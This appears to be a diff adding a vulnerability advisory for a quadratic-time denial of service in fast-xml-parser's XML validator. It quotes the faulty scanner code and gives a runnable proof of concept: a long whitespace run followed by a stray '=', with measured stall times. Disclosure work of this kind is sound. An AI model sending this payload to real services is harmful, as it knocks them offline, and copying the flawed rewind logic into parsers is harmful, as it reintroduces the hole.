@@ -1,0 +1,62 @@
+fast-xml-parser: Quadratic-time (ReDoS-class) denial of service in XMLValidator attribute scanner, default options
+
+### Summary
+
+Reported by Nikhil Agrawal, Mettle Labs; reproduced only against a clean local install of `fast-xml-parser@5.11.2` on their own machine. `scanAttributeTokens` in `src/validator.js` rescans a leading-whitespace run on every loop iteration when it hits a stray `=`, giving Theta(n^2) time. A few-hundred-KB input stalls the event loop for tens of seconds. Reachable on the default path via both `XMLValidator.validate(xml)` and `new XMLParser().parse(xml, true)`, no non-default options.
+
+### Details
+
+
+`src/validator.js`, `scanAttributeTokens` — on a `=` with no attribute name before it, `i` is reset to one past the **token start**, not past the `=`, so the leading-whitespace scan repeats:
+
+```js
+function scanAttributeTokens(attrStr) {
+  const tokens = [];
+  const len = attrStr.length;
+  let i = 0;
+  while (i < len) {
+    const tokenStart = i;
+    // Leading whitespace before the name.
+    while (i < len && isWhiteSpace(attrStr[i])) i++;
+    if (i >= len) break;
+    if (attrStr[i] === '=') {
+      // No name before this '=' — not a valid attribute start.
+      i = tokenStart + 1;      // <-- rewinds to tokenStart+1, NOT past the '=' -> re-scans the whitespace
+      continue;
+    }
+    ...
+```
+
+For an attribute string of the shape `<whitespace run> =`, each outer iteration advances `tokenStart` by one but re-walks the entire remaining whitespace run up to the `=`, so total work is quadratic in the run length. It is reached whenever an element's attribute section is scanned, which both `XMLValidator.validate()` and `XMLParser.parse(xml, true)` (validation enabled) do on the default path. (This scanner is a recent regex -> hand-scanner rewrite; the quadratic rescan is in the rewrite.)
+
+### Proof of concept
+
+
+A few-hundred-KB document hangs the validator. Runnable against a clean `npm i fast-xml-parser@5.11.2`
+(Node >= 18):
+
+```js
+// poc-fxp-quadratic.mjs
+import { XMLValidator, XMLParser } from "fast-xml-parser";
+
+for (const n of [20000, 40000, 80000, 160000]) {
+  const xml = "<a " + " ".repeat(n) + "=>";          // <element><whitespace run>=  -> stray '='
+  const t0 = process.hrtime.bigint();
+  XMLValidator.validate(xml);                          // path 1: validate()
+  const ms = Number(process.hrtime.bigint() - t0) / 1e6;
+  console.log(`validate   n=${n}  ${ms.toFixed(0)} ms`);
+}
+
+// path 2: XMLParser.parse(xml, true) hits the same scanner
+const big = "<a " + " ".repeat(200000) + "=>";
+const t0 = process.hrtime.bigint();
+try { new XMLParser().parse(big, true); } catch (_) {}
+console.log(`parse(.,true) n=200000  ${(Number(process.hrtime.bigint() - t0) / 1e6).toFixed(0)} ms`);
+```
+
+Measured on `fast-xml-parser@5.11.2` (unpatched): n=20k -> 461 ms, 40k -> 1755 ms, 80k -> 7108 ms, 160k -> 29847 ms (~4x per 2x length = quadratic); **200k -> ~45 s**. A ~200 KB request stalls the event loop ~45 s.
+
+### Impact
+
+
+A single few-hundred-KB document sent to any service that validates or parses (with validation) attacker-controlled XML via fast xml-parser stalls the Node event loop for tens of seconds — a remote denial of service on the most-installed XML parser for Node, on the default code path.
